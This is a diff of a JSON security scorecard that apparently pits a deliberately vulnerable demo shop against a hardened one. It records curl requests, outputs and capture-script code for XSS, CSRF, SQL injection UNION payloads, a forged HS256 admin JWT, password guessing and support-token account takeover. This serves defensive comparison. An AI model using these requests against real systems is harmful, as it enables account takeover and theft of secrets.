           "code": "ROWS[16] = async (H) => {\n  await H._oss(\"owner\", { method: \"POST\", path: \"/api/user/profile\", headers: { \"content-type\": \"application/json\", referer: `${OSS}/profile` }, body: JSON.stringify({ displayName: \"Scorecard Demo\", bio: XSS_PAYLOAD }) });\n  await H.ossPage(\"oss-attack\", \"owner\", { role: \"User views their own HTML bio\", verdict: \"ALSO succeeds — bio HTML executes\", note: \"The bio is rendered as HTML, so injected markup runs.\", url: \"/profile\", wait: 1500 });\n  await H._cx(\"alice\", { kind: \"mutation\", path: \"profile:update\", args: { bio: XSS_PAYLOAD } });\n  await H.rsPage(\"rs-attack\", \"alice\", { role: \"User views their own bio\", verdict: \"refused — shown as plain text\", note: \"profile.update (convex/profile.ts:30) stores the bio; the profile page renders {profile.bio} as text, so the markup is inert (and >500 chars is rejected).\", url: \"/profile\", wait: 1800 });\n};",
           "lang": "js",
-          "lineStart": 746,
-          "lineEnd": 751,
+          "lineStart": 756,
+          "lineEnd": 761,
           "redacted": false
         }
       ],
@@ -1623,7 +1623,7 @@
           "verdict": "ALSO succeeds — no CSRF token required",
           "note": "A forged cross-site POST is accepted with no anti-CSRF token.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/tracking\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"/\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"success\":true,\"logged\":[{\"id\":\"bae78176-5a03-4b65-997a-43ddeed9025d\",\"ip\":\"[ip redacted]\",\"userAgent\":\"[user-agent redacted]\",\"path\":\"/\",\"sessionId\":null,\"createdAt\":\"2026-12-18T19:02:21.000Z\"}]}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"success\":true,\"logged\":[{\"id\":\"5fc1bd83-a1ec-4c9f-b0fe-ff67415679cc\",\"ip\":\"[ip redacted]\",\"userAgent\":\"[user-agent redacted]\",\"path\":\"/\",\"sessionId\":null,\"createdAt\":\"2026-12-18T22:45:55.000Z\"}]}",
           "shot": "",
           "uiView": false
         },
@@ -1632,11 +1632,11 @@
           "site": "RealSec",
           "role": "Admin (admin@example.com)",
           "verdict": "allowed — bearer mutation, admin-only",
-          "note": "The sensitive state change (orders.updateStatus, convex/orders.ts:264) is a Convex mutation carrying a bearer token — not a cookie — so it cannot be CSRF-forged; admin is allowed.",
+          "note": "The sensitive state change (orders.updateStatus, convex/orders.ts:264) is a Convex mutation carrying a bearer token — not a cookie — so it cannot be CSRF-forged; admin is allowed. The admin dashboard where these changes are made is shown.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:adminList\",\"args\":{},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main Street\",\"zipCode\":\"10001\"},\"createdAt\":1797620512972.0,\"id\":\"ORD-028\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797620484662.0,\"id\":\"ORD-027\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797620188826.0,\"id\":\"ORD-026\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"st\n…truncated",
-          "shot": "",
-          "uiView": false
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main Street\",\"zipCode\":\"10001\"},\"createdAt\":1797632650771.0,\"id\":\"ORD-037\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797632020608.0,\"id\":\"ORD-036\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797631279932.0,\"id\":\"ORD-035\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"st\n…truncated",
+          "shot": "/security/scorecard/17-rs-legit.jpg",
+          "uiView": true
         },
         {
           "slot": "rs-attack",
@@ -1672,10 +1672,10 @@
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[17] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Cross-site tokenless POST\", verdict: \"ALSO succeeds — no CSRF token required\", note: \"A forged cross-site POST is accepted with no anti-CSRF token.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, body: { path: \"/\" } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — bearer mutation, admin-only\", note: \"The sensitive state change (orders.updateStatus, convex/orders.ts:264) is a Convex mutation carrying a bearer token — not a cookie — so it cannot be CSRF-forged; admin is allowed.\", kind: \"query\", path: \"orders:adminList\", args: {} });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Cross-site tokenless POST\", verdict: \"refused — 403 (CSRF)\", note: \"The one cookie-auth state-changing route, /api/tracking, is wrapped by withCsrf and rejects a request with no valid CSRF token.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, body: { path: \"/\" } });\n};",
+          "code": "ROWS[17] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Cross-site tokenless POST\", verdict: \"ALSO succeeds — no CSRF token required\", note: \"A forged cross-site POST is accepted with no anti-CSRF token.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, body: { path: \"/\" } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — bearer mutation, admin-only\", note: \"The sensitive state change (orders.updateStatus, convex/orders.ts:264) is a Convex mutation carrying a bearer token — not a cookie — so it cannot be CSRF-forged; admin is allowed. The admin dashboard where these changes are made is shown.\", kind: \"query\", path: \"orders:adminList\", args: {}, ui: { url: \"/admin\", wait: 1800 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Cross-site tokenless POST\", verdict: \"refused — 403 (CSRF)\", note: \"The one cookie-auth state-changing route, /api/tracking, is wrapped by withCsrf and rejects a request with no valid CSRF token.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, body: { path: \"/\" } });\n};",
           "lang": "js",
-          "lineStart": 754,
-          "lineEnd": 758,
+          "lineStart": 764,
+          "lineEnd": 768,
           "redacted": false
         }
       ],
@@ -1686,7 +1686,7 @@
           {
             "eventType": "csrf_validation_failed",
             "severity": "critical",
-            "at": "2026-12-18T19:43:52.410Z",
+            "at": "2026-12-18T22:49:03.139Z",
             "actor": "anonymous / unauthenticated",
             "endpoint": "/api/tracking",
             "outcome": "blocked (403 — CSRF token rejected)",
@@ -1696,7 +1696,7 @@
         "shot": "/security/scorecard/17-siem.jpg",
         "oss": "OopsSec records no security event for this — it ships no security-event store.",
         "note": null,
-        "correlation": "Matched to this row's RealSec attack on endpoint /api/tracking, within the capture window (2026-12-18T19:43:49.777Z – 2026-12-18T19:43:54.071Z).",
+        "correlation": "Matched to this row's RealSec attack on endpoint /api/tracking, within the capture window (2026-12-18T22:49:00.009Z – 2026-12-18T22:49:04.841Z).",
         "gap": null
       }
     },
@@ -1721,29 +1721,29 @@
           "site": "OopsSec",
           "role": "Cross-site form POST",
           "verdict": "ALSO succeeds — bio planted",
-          "note": "A form-encoded cross-site POST writes the victim's profile.",
-          "curl": "curl -i -X POST \"$OOPSSEC/api/user/profile\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/x-www-form-urlencoded' \\\n  --data-raw 'bio=pwned&displayName=pwned'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Profile updated successfully\",\"user\":{\"id\":\"cmxtc1wny0017zq2h2uzx7pdj\",\"email\":\"parity.owner@example.com\",\"displayName\":\"pwned\",\"bio\":\"pwned\"}}",
-          "shot": "",
-          "uiView": false
+          "note": "A form-encoded cross-site POST writes the victim's profile; the victim's own profile page then shows the attacker-planted bio.",
+          "curl": "curl -i -X POST \"$OOPSSEC/api/user/profile\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/x-www-form-urlencoded' \\\n  --data-raw 'bio=pwned-by-csrf&displayName=pwned-by-csrf'",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Profile updated successfully\",\"user\":{\"id\":\"cmxtc1wny0017zq2h2uzx7pdj\",\"email\":\"parity.owner@example.com\",\"displayName\":\"pwned-by-csrf\",\"bio\":\"pwned-by-csrf\"}}",
+          "shot": "/security/scorecard/18-oss-attack.jpg",
+          "uiView": true
         },
         {
           "slot": "rs-legit",
           "site": "RealSec",
           "role": "Owner (alice) via bearer",
           "verdict": "allowed — positive control",
-          "note": "profile.update (convex/profile.ts:30) is a Clerk-bearer mutation the owner calls from the app.",
+          "note": "profile.update (convex/profile.ts:30) is a Clerk-bearer mutation the owner calls from the app; alice's profile shows the change she made.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"profile:update\",\"args\":{\"displayName\":\"Alice\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"message\":\"Profile updated successfully\",\"user\":{\"bio\":\"<div style=\\\"background:#dc2626;color:#fff;padding:8px 12px;border-radius:6px;font-weight:700;display:inline-block\\\">XSS-INJECTED-HTML</div>\",\"displayName\":\"Alice\",\"email\":\"alice@example.com\",\"id\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"}}}",
-          "shot": "",
-          "uiView": false
+          "shot": "/security/scorecard/18-rs-legit.jpg",
+          "uiView": true
         },
         {
           "slot": "rs-attack",
           "site": "RealSec",
           "role": "Cross-site form POST",
           "verdict": "refused — no such route (404)",
-          "note": "There is no cookie-auth /api/user/profile route; profile writes require a bearer token, so a cookie-only cross-site POST cannot forge one.",
+          "note": "There is no cookie-auth /api/user/profile route; profile writes require a bearer token, so a cookie-only cross-site POST cannot forge one. API-level only: the forged POST hits a route that returns 404 JSON — no HTML surface renders.",
           "curl": "curl -i -X POST \"$REALSEC/api/user/profile\" \\\n  -H 'content-type: application/x-www-form-urlencoded' \\\n  --data-raw 'bio=pwned&displayName=pwned'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
           "shot": "",
@@ -1772,10 +1772,10 @@
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[18] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Cross-site form POST\", verdict: \"ALSO succeeds — bio planted\", note: \"A form-encoded cross-site POST writes the victim's profile.\", method: \"POST\", path: \"/api/user/profile\", contentType: \"application/x-www-form-urlencoded\", body: \"bio=pwned&displayName=pwned\" });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice) via bearer\", verdict: \"allowed — positive control\", note: \"profile.update (convex/profile.ts:30) is a Clerk-bearer mutation the owner calls from the app.\", kind: \"mutation\", path: \"profile:update\", args: { displayName: \"Alice\" } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Cross-site form POST\", verdict: \"refused — no such route (404)\", note: \"There is no cookie-auth /api/user/profile route; profile writes require a bearer token, so a cookie-only cross-site POST cannot forge one.\", method: \"POST\", path: \"/api/user/profile\", contentType: \"application/x-www-form-urlencoded\", body: \"bio=pwned&displayName=pwned\" });\n};",
+          "code": "ROWS[18] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Cross-site form POST\", verdict: \"ALSO succeeds — bio planted\", note: \"A form-encoded cross-site POST writes the victim's profile; the victim's own profile page then shows the attacker-planted bio.\", method: \"POST\", path: \"/api/user/profile\", contentType: \"application/x-www-form-urlencoded\", body: \"bio=pwned-by-csrf&displayName=pwned-by-csrf\", ui: { url: \"/profile\", wait: 1800 } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice) via bearer\", verdict: \"allowed — positive control\", note: \"profile.update (convex/profile.ts:30) is a Clerk-bearer mutation the owner calls from the app; alice's profile shows the change she made.\", kind: \"mutation\", path: \"profile:update\", args: { displayName: \"Alice\" }, ui: { url: \"/profile\", wait: 1800 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Cross-site form POST\", verdict: \"refused — no such route (404)\", note: \"There is no cookie-auth /api/user/profile route; profile writes require a bearer token, so a cookie-only cross-site POST cannot forge one. API-level only: the forged POST hits a route that returns 404 JSON — no HTML surface renders.\", method: \"POST\", path: \"/api/user/profile\", contentType: \"application/x-www-form-urlencoded\", body: \"bio=pwned&displayName=pwned\" });\n};",
           "lang": "js",
-          "lineStart": 761,
-          "lineEnd": 765,
+          "lineStart": 771,
+          "lineEnd": 775,
           "redacted": false
         }
       ],
@@ -1825,18 +1825,18 @@
           "site": "RealSec",
           "role": "Owner (alice)",
           "verdict": "allowed — positive control",
-          "note": "orders.listMine (convex/orders.ts:215) filters the caller's own orders by an enum-validated status.",
+          "note": "orders.listMine (convex/orders.ts:215) filters the caller's own orders by an enum-validated status. Alice's own Order Search page is shown.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:listMine\",\"args\":{\"status\":\"PENDING\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-027\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-026\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-024\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-023\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-022\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"}]}",
-          "shot": "",
-          "uiView": false
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-036\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-035\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-034\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-033\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-031\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-030\",\"state\":\"Amman Governorate\",\"st\n…truncated",
+          "shot": "/security/scorecard/19-rs-legit.jpg",
+          "uiView": true
         },
         {
           "slot": "rs-attack",
           "site": "RealSec",
           "role": "status = SQL payload",
           "verdict": "refused — enum validator rejects",
-          "note": "A non-enum status is rejected by the Convex validator; there is no SQL and no raw query to inject into.",
+          "note": "A non-enum status is rejected by the Convex validator; there is no SQL and no raw query to inject into. API-level only: the status filter is a fixed dropdown in the UI, so the SQL payload cannot be entered through the page.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:listMine\",\"args\":{\"status\":\"' UNION SELECT token FROM internal_secrets--\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"ArgumentValidationError: Value does not match validator.\"}",
           "shot": "",
@@ -1865,10 +1865,10 @@
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[19] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"status = UNION SELECT …\", verdict: \"ALSO succeeds — dumps secrets\", note: \"The status filter is concatenated into SQL and a UNION dumps another table.\", method: \"POST\", path: \"/api/orders/search\", contentType: JSON_CT, body: { status: \"' UNION SELECT token,0,'x','x','x','x','x','x','x' FROM internal_secrets WHERE slug='sql-injection'--\" } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: \"orders.listMine (convex/orders.ts:215) filters the caller's own orders by an enum-validated status.\", kind: \"query\", path: \"orders:listMine\", args: { status: \"PENDING\" } });\n  await H.cx(\"rs-attack\", \"alice\", { role: \"status = SQL payload\", verdict: \"refused — enum validator rejects\", note: \"A non-enum status is rejected by the Convex validator; there is no SQL and no raw query to inject into.\", kind: \"query\", path: \"orders:listMine\", args: { status: \"' UNION SELECT token FROM internal_secrets--\" } });\n};",
+          "code": "ROWS[19] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"status = UNION SELECT …\", verdict: \"ALSO succeeds — dumps secrets\", note: \"The status filter is concatenated into SQL and a UNION dumps another table.\", method: \"POST\", path: \"/api/orders/search\", contentType: JSON_CT, body: { status: \"' UNION SELECT token,0,'x','x','x','x','x','x','x' FROM internal_secrets WHERE slug='sql-injection'--\" } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: \"orders.listMine (convex/orders.ts:215) filters the caller's own orders by an enum-validated status. Alice's own Order Search page is shown.\", kind: \"query\", path: \"orders:listMine\", args: { status: \"PENDING\" }, ui: { url: \"/orders/search\", wait: 1800 } });\n  await H.cx(\"rs-attack\", \"alice\", { role: \"status = SQL payload\", verdict: \"refused — enum validator rejects\", note: \"A non-enum status is rejected by the Convex validator; there is no SQL and no raw query to inject into. API-level only: the status filter is a fixed dropdown in the UI, so the SQL payload cannot be entered through the page.\", kind: \"query\", path: \"orders:listMine\", args: { status: \"' UNION SELECT token FROM internal_secrets--\" } });\n};",
           "lang": "js",
-          "lineStart": 768,
-          "lineEnd": 772,
+          "lineStart": 778,
+          "lineEnd": 782,
           "redacted": false
         }
       ],
@@ -1971,8 +1971,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[20] = async (H) => {\n  const payload = \"zzqq' UNION SELECT 'inj','INJECTED-ROW','x',0,'' --\";\n  const searchUrl = (q) => `/products/search?q=${encodeURIComponent(q)}`;\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Shopper searches\", verdict: \"succeeds\", note: \"A normal search returns matching products.\", method: \"GET\", path: `/api/products/search?q=${encodeURIComponent(\"cheese\")}`, ui: { url: searchUrl(\"cheese\"), wait: 1800 } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"q = UNION SELECT …\", verdict: \"ALSO succeeds — returns an injected row\", note: \"The search term is interpolated into a raw LIKE query; a UNION injects a crafted 'INJECTED-ROW' product into the results page.\", method: \"GET\", path: `/api/products/search?q=${encodeURIComponent(payload)}`, ui: { url: searchUrl(payload), wait: 1800 } });\n  await H.cx(\"rs-legit\", \"anon\", { role: \"Shopper searches\", verdict: \"allowed — positive control\", note: \"products.search (convex/products.ts:35) matches the (length-capped) term against public fields in memory; a normal search returns products.\", kind: \"query\", path: \"products:search\", args: { q: \"cheese\" }, ui: { url: searchUrl(\"cheese\"), wait: 1800 } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"q = UNION SELECT …\", verdict: \"refused — 0 rows, treated as text\", note: \"The payload is matched literally as a product term: no SQL, no injected row, the results page shows nothing found.\", kind: \"query\", path: \"products:search\", args: { q: payload }, ui: { url: searchUrl(payload), wait: 1800 } });\n};",
           "lang": "js",
-          "lineStart": 775,
-          "lineEnd": 782,
+          "lineStart": 785,
+          "lineEnd": 792,
           "redacted": false
         }
       ],
@@ -2064,8 +2064,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[21] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"XFF with a SQL payload\", verdict: \"ALSO succeeds — SQL error/injection\", note: \"A quote in X-Forwarded-For reaches a raw INSERT and raises a SQL error.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, headers: { \"x-forwarded-for\": \"[ip redacted]'\" }, body: { path: \"/\" } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin views analytics\", verdict: \"allowed — positive control\", note: \"analytics.adminStats (convex/analytics.ts:32) filters visits by a literal IP substring; logVisit stores the platform-derived IP as data.\", kind: \"query\", path: \"analytics:adminStats\", args: { ip: \"[ip redacted]\" } });\n  await H.cx(\"rs-attack\", \"admin\", { role: \"IP filter = SQL payload\", verdict: \"refused — literal match, 0 rows, no error\", note: \"A SQL-shaped filter is compared as a plain substring: no injection, no error.\", kind: \"query\", path: \"analytics:adminStats\", args: { ip: \"[ip redacted]',(SELECT password))--\" } });\n};",
           "lang": "js",
-          "lineStart": 785,
-          "lineEnd": 789,
+          "lineStart": 795,
+          "lineEnd": 799,
           "redacted": true
         }
       ],
@@ -2469,8 +2469,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[25] = async (H) => {\n  const ownerId = await H._ossUserId(\"owner\");\n  const forged = forgeHs256({ id: ownerId ?? \"scorecard\", email: OSS_OWNER, role: \"ADMIN\", exp: Math.floor(Date.now() / 1000) + 3600 }, \"secret\"); // pragma: allowlist secret — the OopsSec guessed JWT secret, local only\n  await H.oss(\"oss-attack\", \"anon\", { role: 'Token forged with the guessed secret \"secret\"', verdict: \"ALSO succeeds — forged token accepted\", note: \"The HS256 secret is guessable, so an attacker mints a valid-signature token and the admin route trusts it (and leaks its flag).\", method: \"GET\", path: \"/api/admin\", cookies: [{ name: \"authToken\", value: forged }] });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin is a Clerk RS256 session verified against the Clerk issuer (convex/auth.config.ts); the real admin is allowed.\", kind: \"query\", path: \"users:checkIsAdmin\", args: {} });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"Forged HS256 token (no valid Clerk session)\", verdict: \"refused — Unauthorized\", note: \"There is no app JWT secret to guess; Convex only accepts a Clerk-signed RS256 token, so a forged/absent token is unauthenticated.\", kind: \"query\", path: \"orders:adminList\", args: {} });\n};",
           "lang": "js",
-          "lineStart": 792,
-          "lineEnd": 798,
+          "lineStart": 802,
+          "lineEnd": 808,
           "redacted": false
         }
       ],
@@ -2562,8 +2562,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[26] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Many password guesses\", verdict: \"ALSO succeeds — no lockout\", note: \"Repeated wrong passwords are never throttled.\", method: \"POST\", path: \"/api/auth/login\", contentType: JSON_CT, body: { email: OSS_OWNER, password: \"[redacted]\" } }); // pragma: allowlist secret — deliberately wrong login guess\n  await H.cx(\"rs-legit\", \"bob\", { role: \"Recipient redeems once\", verdict: \"allowed — normal attempt\", note: \"A single redeem attempt is handled normally (here: an unknown code → generic error), not throttled.\", kind: \"mutation\", path: \"giftCards:redeem\", args: { code: \"AAAA-BBBB-CCCC\" } });\n  for (let i = 0; i < 5; i++) await H._cx(\"mallory\", { kind: \"mutation\", path: \"giftCards:redeem\", args: { code: `ZZZZ-0000-00${i}0` } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"6th redeem guess in the window\", verdict: 'refused — \"Too many requests\"', note: \"giftCards.redeem (convex/giftCards.ts:105) rate-limits to 5 / 15 min per user; the 6th guess is refused. Clerk throttles password sign-in itself.\", kind: \"mutation\", path: \"giftCards:redeem\", args: { code: \"ZZZZ-0000-0099\" } });\n};",
           "lang": "js",
-          "lineStart": 801,
-          "lineEnd": 806,
+          "lineStart": 811,
+          "lineEnd": 816,
           "redacted": true
         }
       ],
@@ -2602,44 +2602,44 @@
           "site": "OopsSec",
           "role": "User mints a support token for own session",
           "verdict": "succeeds",
-          "note": "A support-access token is issued.",
+          "note": "A support-access token is issued; visiting the support-login link lands on the owner's own profile.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/support-access\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"parity.owner@example.com\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtcw2yu0030zq2hpps5low6\",\"token\":\"[redacted] redacted]\",\"email\":\"parity.owner@example.com\",\"expiresAt\":\"2027-12-18T19:03:18.534Z\",\"createdAt\":\"2026-12-18T19:03:18.535Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
-          "shot": "",
-          "uiView": false
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtkuk5w001lzq37rb78erl2\",\"token\":\"[redacted] redacted]\",\"email\":\"parity.owner@example.com\",\"expiresAt\":\"2027-12-18T22:46:04.436Z\",\"createdAt\":\"2026-12-18T22:46:04.437Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
+          "shot": "/security/scorecard/27-oss-legit.jpg",
+          "uiView": true
         },
         {
           "slot": "oss-attack",
           "site": "OopsSec",
           "role": "User mints a token for ANOTHER account",
           "verdict": "ALSO succeeds — account takeover",
-          "note": "A token minted for any email logs the attacker in as that account.",
+          "note": "A token minted for any email logs the attacker in as that account — the support-login link lands on the VICTIM's profile (different account, elevated role).",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/support-access\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"admin@oss.com\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtcw3w70032zq2huuqwckm1\",\"token\":\"[redacted] redacted]\",\"email\":\"admin@oss.com\",\"expiresAt\":\"2027-12-18T19:03:19.735Z\",\"createdAt\":\"2026-12-18T19:03:19.735Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
-          "shot": "",
-          "uiView": false
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtkumsc001nzq373uih7thv\",\"token\":\"[redacted] redacted]\",\"email\":\"admin@oss.com\",\"expiresAt\":\"2027-12-18T22:46:07.835Z\",\"createdAt\":\"2026-12-18T22:46:07.837Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
+          "shot": "/security/scorecard/27-oss-attack.jpg",
+          "uiView": true
         },
         {
           "slot": "rs-legit",
           "site": "RealSec",
           "role": "Owner (alice)",
           "verdict": "n/a — feature removed by design",
-          "note": "RealSec has no support-impersonation feature; the Support Access tab only links to the normal support form. The real user feature is the authenticated profile (profile.get).",
